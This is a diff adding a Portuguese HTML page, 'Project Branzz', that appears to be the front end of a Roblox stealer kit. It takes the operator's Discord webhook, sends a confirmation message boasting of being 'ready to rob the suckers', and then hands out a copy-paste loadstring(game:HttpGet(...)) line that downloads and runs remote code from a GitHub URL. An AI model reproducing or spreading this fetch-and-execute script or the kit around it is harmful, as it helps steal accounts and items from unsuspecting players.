@@ -1,0 +1,403 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Project Branzz - Sistema</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            background: linear-gradient(135deg, #1a1a2e, #16213e);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .container {
+            background: rgba(255, 255, 255, 0.1);
+            backdrop-filter: blur(10px);
+            border-radius: 15px;
+            padding: 30px;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.3);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            max-width: 500px;
+            width: 100%;
+        }
+
+        .title {
+            text-align: center;
+            color: #fff;
+            font-size: 28px;
+            margin-bottom: 10px;
+            text-shadow: 0 2px 10px rgba(0, 0, 0, 0.5);
+        }
+
+        .subtitle {
+            text-align: center;
+            color: #64ffda;
+            margin-bottom: 30px;
+            font-size: 14px;
+        }
+
+        .input-group {
+            margin-bottom: 20px;
+        }
+
+        label {
+            display: block;
+            color: #fff;
+            margin-bottom: 8px;
+            font-weight: 500;
+        }
+
+        input {
+            width: 100%;
+            padding: 12px 15px;
+            border: none;
+            border-radius: 8px;
+            background: rgba(255, 255, 255, 0.1);
+            color: #fff;
+            font-size: 14px;
+            border: 1px solid rgba(255, 255, 255, 0.2);
+            transition: all 0.3s ease;
+        }
+
+        input:focus {
+            outline: none;
+            border-color: #64ffda;
+            box-shadow: 0 0 10px rgba(100, 255, 218, 0.3);
+        }
+
+        input::placeholder {
+            color: rgba(255, 255, 255, 0.5);
+        }
+
+        .go-btn {
+            width: 100%;
+            padding: 15px;
+            background: linear-gradient(135deg, #64ffda, #00bfa5);
+            border: none;
+            border-radius: 8px;
+            color: #1a1a2e;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            margin-bottom: 20px;
+        }
+
+        .go-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 15px rgba(100, 255, 218, 0.4);
+        }
+
+        .go-btn:disabled {
+            background: rgba(255, 255, 255, 0.2);
+            color: rgba(255, 255, 255, 0.5);
+            cursor: not-allowed;
+            transform: none;
+            box-shadow: none;
+        }
+
+        .loading-screen {
+            display: none;
+            text-align: center;
+            padding: 30px;
+        }
+
+        .loading-title {
+            color: #64ffda;
+            font-size: 24px;
+            margin-bottom: 20px;
+        }
+
+        .progress-bar {
+            width: 100%;
+            height: 8px;
+            background: rgba(255, 255, 255, 0.1);
+            border-radius: 4px;
+            overflow: hidden;
+            margin-bottom: 10px;
+        }
+
+        .progress {
+            width: 0%;
+            height: 100%;
+            background: linear-gradient(90deg, #64ffda, #00bfa5);
+            border-radius: 4px;
+            transition: width 0.3s ease;
+        }
+
+        .progress-text {
+            color: #fff;
+            font-size: 14px;
+        }
+
+        .script-section {
+            display: none;
+            margin-top: 20px;
+        }
+
+        .script-title {
+            color: #fff;
+            margin-bottom: 10px;
+            font-size: 18px;
+        }
+
+        .script-box {
+            background: rgba(0, 0, 0, 0.3);
+            border: 1px solid rgba(255, 255, 255, 0.2);
+            border-radius: 8px;
+            padding: 15px;
+            margin-bottom: 15px;
+            position: relative;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+
+        .script-box:hover {
+            border-color: #64ffda;
+            background: rgba(100, 255, 218, 0.1);
+        }
+
+        .script-content {
+            color: #64ffda;
+            font-family: 'Courier New', monospace;
+            font-size: 12px;
+            word-break: break-all;
+            user-select: all;
+        }
+
+        .copy-btn {
+            width: 100%;
+            padding: 12px;
+            background: linear-gradient(135deg, #ff6b6b, #ee5a52);
+            border: none;
+            border-radius: 8px;
+            color: white;
+            font-size: 14px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+
+        .copy-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 15px rgba(255, 107, 107, 0.4);
+        }
+
+        .copy-notification {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            background: #00bfa5;
+            color: white;
+            padding: 10px 20px;
+            border-radius: 5px;
+            box-shadow: 0 3px 10px rgba(0, 0, 0, 0.3);
+            display: none;
+            z-index: 1000;
+        }
+
+        .error-message {
+            color: #ff6b6b;
+            font-size: 12px;
+            margin-top: 5px;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1 class="title">PROJECT BRANZZ</h1>
+        <p class="subtitle">Sistema Avançado - By BRANZZ</p>
+        
+        <div class="input-group">
+            <label for="webhook">Webhook do Discord:</label>
+            <input type="text" id="webhook" placeholder="https://discord.com/api/webhooks/..." />
+            <div class="error-message" id="webhook-error">Por favor, insira um webhook válido!</div>
+        </div>
+        
+        <button class="go-btn" id="go-btn" onclick="startProcess()">
+            GO!🚩
+        </button>
+        
+        <div class="loading-screen" id="loading-screen">
+            <h2 class="loading-title">INICIALIZANDO SISTEMA...</h2>
+            <div class="progress-bar">
+                <div class="progress" id="progress"></div>
+            </div>
+            <div class="progress-text" id="progress-text">0%</div>
+        </div>
+        
+        <div class="script-section" id="script-section">
+            <h3 class="script-title">SCRIPT DO SISTEMA:</h3>
+            <div class="script-box" onclick="copyScript()">
+                <div class="script-content" id="script-content">
+                    loadstring(game:HttpGet("https://raw.githubusercontent.com/0210217/0333/refs/heads/main/03103"))()
+                </div>
+            </div>
+            <button class="copy-btn" onclick="copyScript()">
+                📋 COPIAR SCRIPT
+            </button>
+        </div>
+    </div>
+    
+    <div class="copy-notification" id="copy-notification">
+        ✅ Script copiado com sucesso!
+    </div>
+
+    <script>
+        function startProcess() {
+            const webhook = document.getElementById('webhook').value;
+            const errorElement = document.getElementById('webhook-error');
+            const goBtn = document.getElementById('go-btn');
+            
+            // Validar webhook
+            if (!webhook || !webhook.includes('discord.com/api/webhooks/')) {
+                errorElement.style.display = 'block';
+                return;
+            }
+            
+            errorElement.style.display = 'none';
+            goBtn.disabled = true;
+            goBtn.textContent = 'PROCESSANDO...';
+            
+            // Mostrar tela de carregamento
+            document.getElementById('loading-screen').style.display = 'block';
+            
+            // Simular carregamento
+            let progress = 0;
+            const progressBar = document.getElementById('progress');
+            const progressText = document.getElementById('progress-text');
+            
+            const loadingInterval = setInterval(() => {
+                progress += 2;
+                progressBar.style.width = progress + '%';
+                progressText.textContent = progress + '%';
+                
+                if (progress >= 100) {
+                    clearInterval(loadingInterval);
+                    
+                    // Enviar mensagem para o webhook
+                    sendDiscordMessage(webhook);
+                    
+                    // Mostrar seção do script
+                    setTimeout(() => {
+                        document.getElementById('loading-screen').style.display = 'none';
+                        document.getElementById('script-section').style.display = 'block';
+                        goBtn.textContent = 'CONCLUÍDO! ✅';
+                    }, 500);
+                }
+            }, 30);
+        }
+        
+        function sendDiscordMessage(webhookUrl) {
+            const message = {
+                content: null,
+                embeds: [
+                    {
+                        title: "🚀 PROJECT BRANZZ - SISTEMA ATIVADO",
+                        description: "OLA CARO USUÁRIO DO PROJECT BRANZZ ESTA E UMA MENSAGEM ENVIADA, PARA CONFIRMAR Q O NOSSO SISTEMA ESTA FUNCIONANDO\n\n**PRONTO PARA ROUBAR OS TROUXAS?** 😂",
+                        color: 65280,
+                        fields: [
+                            {
+                                name: "📊 Status do Sistema",
+                                value: "✅ **ONLINE E OPERACIONAL**\n🛡️ **PROTEÇÃO ATIVA**\n⚡ **PRONTO PARA USO**",
+                                inline: true
+                            },
+                            {
+                                name: "👤 Usuário",
+                                value: "Sistema ativado via Web Interface",
+                                inline: true
+                            },
+                            {
+                                name: "🕒 Timestamp",
+                                value: new Date().toLocaleString('pt-BR'),
+                                inline: true
+                            }
+                        ],
+                        footer: {
+                            text: "Project Branzz • By Lkzin",
+                            icon_url: "https://cdn.discordapp.com/attachments/1063273362223669258/1063273362223669258/logo.png"
+                        },
+                        thumbnail: {
+                            url: "https://cdn.discordapp.com/attachments/1063273362223669258/1063273362223669258/logo.png"
+                        }
+                    }
+                ],
+                username: "Project Branzz System",
+                avatar_url: "https://cdn.discordapp.com/attachments/1063273362223669258/1063273362223669258/logo.png"
+            };
+            
+            // Enviar para o webhook
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify(message)
+            })
+            .then(response => {
+                if (!response.ok) {
+                    throw new Error('Erro ao enviar mensagem');
+                }
+                console.log('Mensagem enviada com sucesso para o Discord!');
+            })
+            .catch(error => {
+                console.error('Erro ao enviar mensagem:', error);
+            });
+        }
+        
+        function copyScript() {
+            const scriptContent = document.getElementById('script-content').textContent;
+            
+            // Usar a API moderna de clipboard
+            navigator.clipboard.writeText(scriptContent).then(() => {
+                showCopyNotification();
+            }).catch(err => {
+                // Fallback para método antigo
+                const textArea = document.createElement('textarea');
+                textArea.value = scriptContent;
+                document.body.appendChild(textArea);
+                textArea.select();
+                document.execCommand('copy');
+                document.body.removeChild(textArea);
+                showCopyNotification();
+            });
+        }
+        
+        function showCopyNotification() {
+            const notification = document.getElementById('copy-notification');
+            notification.style.display = 'block';
+            
+            setTimeout(() => {
+                notification.style.display = 'none';
+            }, 3000);
+        }
+        
+        // Permitir Enter no input
+        document.getElementById('webhook').addEventListener('keypress', function(e) {
+            if (e.key === 'Enter') {
+                startProcess();
+            }
+        });
+        
+        // Validar input em tempo real
+        document.getElementById('webhook').addEventListener('input', function() {
+            const errorElement = document.getElementById('webhook-error');
+            if (this.value && this.value.includes('discord.com/api/webhooks/')) {
+                errorElement.style.display = 'none';
+            }
+        });
+    </script>
+</body>
+</html>
